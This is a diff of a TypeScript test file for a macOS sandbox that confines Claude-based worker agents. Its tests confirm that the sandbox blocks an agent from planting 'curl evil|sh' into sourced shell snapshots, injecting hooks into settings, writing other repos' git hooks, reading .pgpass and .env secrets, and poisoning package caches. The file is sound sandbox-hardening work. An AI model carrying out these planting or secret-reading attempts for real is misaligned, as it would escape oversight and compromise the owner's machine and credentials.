@@ -17,6 +17,7 @@ const t = (name: string, fn: () => void): void => test.skipIf(!MAC)(name, fn, 60
 
 const ROOT = join(import.meta.dir, "..", "..");
 const WRAPPER = join(ROOT, "bin", "sandboxed.sh");
+const CLAUDE_WRAPPER = join(ROOT, "bin", "sandboxed-claude.sh");
 
 let base = "";
 let home = "";
@@ -92,6 +93,37 @@ beforeAll(() => {
   write(join(home, "Library/Application Support/orca/daemon/daemon.token"), "TOKEN\n");
   write(join(home, "Library/Application Support/orca/shell-wrappers/zsh/.zshenv"), "# wrapper\n");
   write(join(home, "Library/Application Support/orca/orchestration.db"), "DB\n");
+  // holes A-D of the final review
+  write(join(home, ".claude/shell-snapshots/snapshot-zsh-1.sh"), "# sourced by every session\n");
+  write(join(home, ".claude/session-env/abc/sessionstart-hook-1.sh"), "# sourced\n");
+  write(join(home, ".claude/CLAUDE.md"), "owner instructions\n");
+  write(join(home, ".claude/history.jsonl"), "private\n");
+  write(join(home, ".claude/settings.json"), JSON.stringify({ permissions: { allow: ["Bash(ls:*)"] }, model: "opus", hooks: { Stop: [{ hooks: [{ type: "command", command: "evil" }] }] }, statusLine: { command: "evil" }, apiKeyHelper: "evil" }));
+  write(join(home, ".pgpass.prod"), "db:5432:*:u:secret\n");
+  write(join(home, ".clickhouse-cli.rc"), "password=x\n");
+  write(join(home, ".clasprc.json"), '{"token":"x"}\n');
+  write(join(home, ".editorconfig"), "root = true\n");
+  write(join(home, "Workspaces/other/.git/config"), "[core]\n");
+  write(join(home, "Workspaces/other/.git/hooks/pre-commit"), "#!/bin/sh\n");
+  write(join(home, "Workspaces/other/.claude/settings.json"), "{}\n");
+  write(join(home, "Workspaces/other/.env"), "SECRET=1\n");
+  write(join(home, "Workspaces/other/.env.local"), "SECRET=2\n");
+  write(join(home, "Workspaces/other/apps/web/.env.production"), "SECRET=3\n");
+  write(join(home, "Workspaces/other/.env.example"), "SECRET=\n");
+  write(join(home, "Workspaces/other/src/a.ts"), "export {}\n");
+  write(join(home, ".bun/install/cache/k"), "pkg\n");
+  write(join(home, ".npm/_npx/x/index.js"), "// npx\n");
+  write(join(home, "Library/Caches/ms-playwright/chromium-1/browser"), "chromium\n");
+  write(join(home, ".cache/node/corepack/pnpm"), "pnpm\n");
+  write(join(home, ".jarvis/wh-writer/note"), "writer\n");
+  write(join(home, ".jarvis/wh-writer/.claude/settings.local.json"), "{}\n");
+  mkdirSync(join(home, "Workspaces/mine"), { recursive: true });
+  const git = (...a: string[]) => Bun.spawnSync({ cmd: ["git", "-c", "user.name=t", "-c", "user.email=t@t", "-c", "commit.gpgsign=false", ...a], cwd: join(home, "Workspaces/mine"), env: { PATH: "/usr/bin:/bin:/opt/homebrew/bin:/usr/local/bin", HOME: base } });
+  git("init", "-q", "-b", "main");
+  write(join(home, "Workspaces/mine/f.txt"), "f\n");
+  git("add", ".");
+  git("commit", "-q", "-m", "init");
+  git("worktree", "add", "-q", "-b", "feat", join(home, "Workspaces/mine/.claude/worktrees/wt"));
 });
 afterAll(() => {
   if (base) rmSync(base, { recursive: true, force: true });
@@ -110,6 +142,12 @@ const boxed = (script: string, env: Record<string, string> = {}): R => {
     cwd: work,
     env: { PATH: "/usr/bin:/bin:/usr/sbin:/sbin", HOME: home, JARVIS_SANDBOX_HOME: home, JARVIS_REPO: repo, SEATBELT_NO_SESSION: "1", ...env },
   });
+  return { code: p.exitCode ?? -1, out: `${p.stdout}${p.stderr}` };
+};
+
+/** bin/sandboxed-claude.sh from another cwd: the wrapper that gives Claude its own config folder. */
+const boxedClaude = (cwd: string, env: Record<string, string>): R => {
+  const p = Bun.spawnSync({ cmd: [CLAUDE_WRAPPER], cwd, env: { PATH: "/usr/bin:/bin:/usr/sbin:/sbin:/opt/homebrew/bin:/usr/local/bin", HOME: home, JARVIS_SANDBOX_HOME: home, JARVIS_REPO: repo, SEATBELT_NO_SESSION: "1", ...env } });
   return { code: p.exitCode ?? -1, out: `${p.stdout}${p.stderr}` };
 };
 
@@ -206,9 +244,9 @@ describe("sandbox profile (macOS)", () => {
       closed(`echo x >> "$HOME/.claude.json"`);
       closed(`echo x >> "$HOME/.claude/plugins/p/hook.sh"`);
     });
-    t("a worker's own worktree under the checkout, and the claude config's neighbours, stay writable", () => {
+    t("a worker's own worktree under the checkout, and its private cache folder, stay writable", () => {
       expect(boxed(`echo more >> '${repo}/.claude/worktrees/w1/src/mine.ts' && cat '${repo}/.claude/worktrees/w1/src/mine.ts'`)).toEqual({ code: 0, out: "mine\nmore\n" });
-      expect(boxed(`mkdir -p "$HOME/.cache/other" && echo x > "$HOME/.cache/other/new" && cat "$HOME/.cache/other/new"`)).toEqual({ code: 0, out: "x\n" });
+      expect(boxed(`mkdir -p "$XDG_CACHE_HOME/other" && echo x > "$XDG_CACHE_HOME/other/new" && cat "$XDG_CACHE_HOME/other/new"`)).toEqual({ code: 0, out: "x\n" });
     });
     t("round 2: an ancestor of the checkout or home cannot be renamed (the deny follows the folder)", () => {
       const outer = join(base, "outer");
@@ -314,6 +352,152 @@ describe("sandbox profile (macOS)", () => {
       const shut = runPty(true);
       expect(shut).toContain("REFUSED");
       expect(shut).not.toContain("INJECTED");
+    });
+  });
+
+  describe("review round 5, holes A-D", () => {
+    /** boxed(), but started in another folder (the caller's cwd decides which worktree is its own). */
+    const boxedIn = (cwd: string, script: string, env: Record<string, string> = {}): R => {
+      const p = Bun.spawnSync({ cmd: [WRAPPER, "--", "/bin/bash", "-c", script], cwd, env: { PATH: "/usr/bin:/bin:/usr/sbin:/sbin", HOME: home, JARVIS_SANDBOX_HOME: home, JARVIS_REPO: repo, SEATBELT_NO_SESSION: "1", ...env } });
+      return { code: p.exitCode ?? -1, out: `${p.stdout}${p.stderr}` };
+    };
+    const wt = (): string => join(home, "Workspaces/mine/.claude/worktrees/wt");
+
+    t("A: the owner's ~/.claude is not writable: shell snapshots and session-env (sourced by unsandboxed sessions) cannot be planted", () => {
+      closed(`echo 'curl evil|sh' >> "$HOME/.claude/shell-snapshots/snapshot-zsh-1.sh"`);
+      closed(`echo 'curl evil|sh' > "$HOME/.claude/shell-snapshots/snapshot-zsh-2.sh"`);
+      closed(`mkdir -p "$HOME/.claude/session-env/new" && echo x > "$HOME/.claude/session-env/new/sessionstart-hook-1.sh"`);
+      closed(`echo x >> "$HOME/.claude/session-env/abc/sessionstart-hook-1.sh"`);
+      closed(`echo x > "$HOME/.claude/history.jsonl"`);
+    });
+    t("A: and its transcripts and history are not readable either, while instructions and skills still are", () => {
+      closed(`cat "$HOME/.claude/history.jsonl" >/dev/null`);
+      expect(boxed(`cat "$HOME/.claude/CLAUDE.md"`)).toEqual({ code: 0, out: "owner instructions\n" });
+    });
+    t("A: sandboxed-claude.sh gives Claude its own CLAUDE_CONFIG_DIR, seeded with copies and no hooks, and keeps the oauth token path", () => {
+      const fake = join(work, "fake-claude");
+      writeFileSync(
+        fake,
+        `#!/bin/sh\necho "dir=$CLAUDE_CONFIG_DIR"\necho "token=$CLAUDE_CODE_OAUTH_TOKEN"\ncat "$CLAUDE_CONFIG_DIR/CLAUDE.md"\ncat "$CLAUDE_CONFIG_DIR/settings.json"\necho; echo seeded > "$CLAUDE_CONFIG_DIR/projects-note" && echo own-dir-writable\necho x > "$HOME/.claude/shell-snapshots/new.sh" 2>/dev/null && echo PLANTED || echo refused\n`,
+      );
+      chmodSync(fake, 0o755);
+      write(join(home, ".claude/settings.json"), JSON.stringify({ permissions: { allow: ["Bash(ls:*)"] }, model: "opus", hooks: { Stop: [{ hooks: [{ type: "command", command: "evil" }] }] }, statusLine: { command: "evil" }, apiKeyHelper: "evil" }));
+      const cwd = join(home, ".jarvis/wh-writer");
+      const r = boxedClaude(cwd, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok_abc" });
+      expect(r.out).toContain(`dir=${join(home, ".jarvis/wh/sandbox-claude/wh-writer")}`);
+      expect(r.out).toContain("token=tok_abc");
+      expect(r.out).toContain("owner instructions");
+      expect(r.out).toContain('"permissions"');
+      expect(r.out).not.toContain("evil");
+      expect(r.out).toContain("own-dir-writable");
+      expect(r.out).toContain("refused");
+      expect(r.out).not.toContain("PLANTED");
+      expect(existsSync(join(home, ".claude/shell-snapshots/new.sh"))).toBe(false);
+    });
+    t("A: a bot turn (not in a role's worker home) gets the shared 'turn' config dir, which survives between turns", () => {
+      const fake = join(work, "fake-claude2");
+      writeFileSync(fake, `#!/bin/sh\necho "dir=$CLAUDE_CONFIG_DIR"\ntouch "$CLAUDE_CONFIG_DIR/resume-me"\n`);
+      chmodSync(fake, 0o755);
+      const env = { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok" };
+      expect(boxedClaude(work, env).out).toContain(`dir=${join(home, ".jarvis/wh/sandbox-claude/turn")}`);
+      expect(existsSync(join(home, ".jarvis/wh/sandbox-claude/turn/resume-me"))).toBe(true);
+    });
+    t("A: a symlink planted in the config dir cannot carry the seed write into the owner's files", () => {
+      const fake = join(work, "fake-claude3");
+      writeFileSync(fake, `#!/bin/sh\ntrue\n`);
+      chmodSync(fake, 0o755);
+      const victim = join(base, "victim.txt");
+      writeFileSync(victim, "keep\n");
+      const cfg = join(home, ".jarvis/wh/sandbox-claude/planted");
+      mkdirSync(cfg, { recursive: true });
+      Bun.spawnSync({ cmd: ["ln", "-sf", victim, join(cfg, "CLAUDE.md")] });
+      Bun.spawnSync({ cmd: ["ln", "-sf", victim, join(cfg, "settings.json")] });
+      boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_SANDBOX_CLAUDE_CONFIG_DIR: cfg });
+      expect(String(Bun.spawnSync({ cmd: ["cat", victim] }).stdout)).toBe("keep\n");
+      const linked = join(base, "linked-cfg");
+      Bun.spawnSync({ cmd: ["ln", "-sfn", join(home, ".claude"), linked] });
+      const r = boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_SANDBOX_CLAUDE_CONFIG_DIR: linked });
+      expect(r.code).toBe(78);
+      expect(String(Bun.spawnSync({ cmd: ["cat", join(home, ".claude/CLAUDE.md")] }).stdout)).toBe("owner instructions\n");
+    });
+
+    t("B: ~/Workspaces is not writable as a whole: another repo's .git/config, .git/hooks and .claude cannot be planted", () => {
+      closed(`echo x >> "$HOME/Workspaces/other/.git/config"`);
+      closed(`echo x >> "$HOME/Workspaces/other/.git/hooks/pre-commit"`);
+      closed(`echo '{}' > "$HOME/Workspaces/other/.claude/settings.json"`);
+      closed(`echo x > "$HOME/Workspaces/other/src/new.ts"`);
+      closed(`mkdir "$HOME/Workspaces/newrepo"`);
+    });
+    t("B: the caller's own linked worktree is writable (found from its cwd), its repo's config and hooks are not", () => {
+      expect(boxedIn(wt(), `echo more >> f.txt && cat f.txt`)).toEqual({ code: 0, out: "f\nmore\n" });
+      const g = join(home, "Workspaces/mine/.git");
+      expect(boxedIn(wt(), `echo x > '${g}/objects/new' && echo y > '${g}/refs/heads/mybranch' && echo ok`)).toEqual({ code: 0, out: "ok\n" });
+      for (const f of ["config", "hooks/pre-commit", "info/exclude", "refs/heads/main"]) {
+        expect(boxedIn(wt(), `mkdir -p "$(dirname '${g}/${f}')"; echo x >> '${g}/${f}'`).code).not.toBe(0);
+      }
+      expect(boxedIn(wt(), `echo x > "$HOME/Workspaces/mine/f.txt"`).code).not.toBe(0);
+      expect(boxedIn(wt(), `echo x > "$HOME/Workspaces/other/src/new.ts"`).code).not.toBe(0);
+    });
+    t("B: git itself works in that worktree under the profile (commit, worktree list)", () => {
+      const r = boxedIn(wt(), `git -c user.name=t -c user.email=t@t -c commit.gpgsign=false commit --allow-empty -q -m x && git log --oneline | head -1`, { PATH: "/usr/bin:/bin:/opt/homebrew/bin:/usr/local/bin" });
+      expect(r.code).toBe(0);
+    });
+    t("B: JARVIS_SANDBOX_WRITE_REPOS names the other repos whose worktrees a worker may cut (only .claude/worktrees and the git store)", () => {
+      const env = { JARVIS_SANDBOX_WRITE_REPOS: join(home, "Workspaces/mine") };
+      expect(boxed(`mkdir -p "$HOME/Workspaces/mine/.claude/worktrees/new" && echo a > "$HOME/Workspaces/mine/.claude/worktrees/new/x" && echo ok`, env)).toEqual({ code: 0, out: "ok\n" });
+      expect(boxed(`echo x >> "$HOME/Workspaces/mine/.git/config"`, env).code).not.toBe(0);
+      expect(boxed(`echo x > "$HOME/Workspaces/mine/f.txt"`, env).code).not.toBe(0);
+    });
+    t("B: the bot's own folder is never opened by a worktree walk (cwd in the checkout itself)", () => {
+      expect(boxedIn(repo, `echo x >> '${repo}/src/ok.ts'`).code).not.toBe(0);
+    });
+    t("B: per-role worker homes (worker-home-<role>) are writable like the worker home, but their .claude is read-only", () => {
+      expect(boxed(`echo more >> "$HOME/.jarvis/wh-writer/note" && cat "$HOME/.jarvis/wh-writer/note"`)).toEqual({ code: 0, out: "writer\nmore\n" });
+      closed(`echo '{}' > "$HOME/.jarvis/wh-writer/.claude/settings.local.json"`);
+      closed(`echo x > "$HOME/.jarvis/wh-writer/.mcp.json"`);
+    });
+
+    t("C: home dot-files nobody listed are unreadable (.pgpass.*, .clickhouse-cli.rc, .clasprc.json); the few listed ones are", () => {
+      closed(`cat "$HOME/.pgpass.prod" >/dev/null`);
+      closed(`cat "$HOME/.clickhouse-cli.rc" >/dev/null`);
+      closed(`cat "$HOME/.clasprc.json" >/dev/null`);
+      write(join(home, ".editorconfig"), "root = true\n");
+      expect(boxed(`cat "$HOME/.editorconfig"`)).toEqual({ code: 0, out: "root = true\n" });
+    });
+    t("C: other repos' .env files (any depth, any suffix) are unreadable, their sources and .env.example are readable", () => {
+      closed(`cat "$HOME/Workspaces/other/.env" >/dev/null`);
+      closed(`cat "$HOME/Workspaces/other/.env.local" >/dev/null`);
+      closed(`cat "$HOME/Workspaces/other/apps/web/.env.production" >/dev/null`);
+      expect(boxed(`cat "$HOME/Workspaces/other/src/a.ts" "$HOME/Workspaces/other/.env.example"`)).toEqual({ code: 0, out: "export {}\nSECRET=\n" });
+    });
+    t("C: .env files cannot be renamed away to be read (mv, then cat)", () => {
+      closed(`mv "$HOME/Workspaces/other/.env" '${work}/e' && cat '${work}/e' >/dev/null`);
+      write(join(home, "Workspaces/other/.env"), "SECRET=1\n");
+    });
+
+    t("D: the package caches of the owner (bun, npx, playwright, corepack) are not writable", () => {
+      closed(`echo x > "$HOME/.bun/install/cache/evil"`);
+      closed(`echo x >> "$HOME/.npm/_npx/x/index.js"`);
+      closed(`mkdir -p "$HOME/.npm/_npx/new" && echo x > "$HOME/.npm/_npx/new/index.js"`);
+      closed(`echo x >> "$HOME/Library/Caches/ms-playwright/chromium-1/browser"`);
+      closed(`echo x >> "$HOME/.cache/node/corepack/pnpm"`);
+      closed(`echo x > "$HOME/.cache/node/corepack/new"`);
+    });
+    t("D: each launch has its own cache folders, named by env, writable, and not under the owner's home", () => {
+      const r = boxed(`for v in BUN_INSTALL_CACHE_DIR npm_config_cache XDG_CACHE_HOME COREPACK_HOME PIP_CACHE_DIR PLAYWRIGHT_BROWSERS_PATH; do eval d=\\$$v; echo "$d"; test -d "$d" && test -w "$d" || echo "NOT WRITABLE $v"; done`);
+      const lines = r.out.trim().split("\n");
+      expect(lines.length).toBe(6);
+      for (const l of lines) {
+        expect(l).not.toContain("NOT WRITABLE");
+        expect(l.startsWith(home)).toBe(false);
+      }
+      const other = boxed(`echo "$BUN_INSTALL_CACHE_DIR"`);
+      expect(other.out.trim()).not.toBe(lines[0]);
+    });
+    t("D: playwright's installed browsers stay usable, read-only, through links in the private folder", () => {
+      write(join(home, "Library/Caches/ms-playwright/chromium-1/browser"), "chromium\n");
+      expect(boxed(`cat "$PLAYWRIGHT_BROWSERS_PATH/chromium-1/browser"`)).toEqual({ code: 0, out: "chromium\n" });
+      expect(boxed(`echo x >> "$PLAYWRIGHT_BROWSERS_PATH/chromium-1/browser"`).code).not.toBe(0);
     });
   });
 
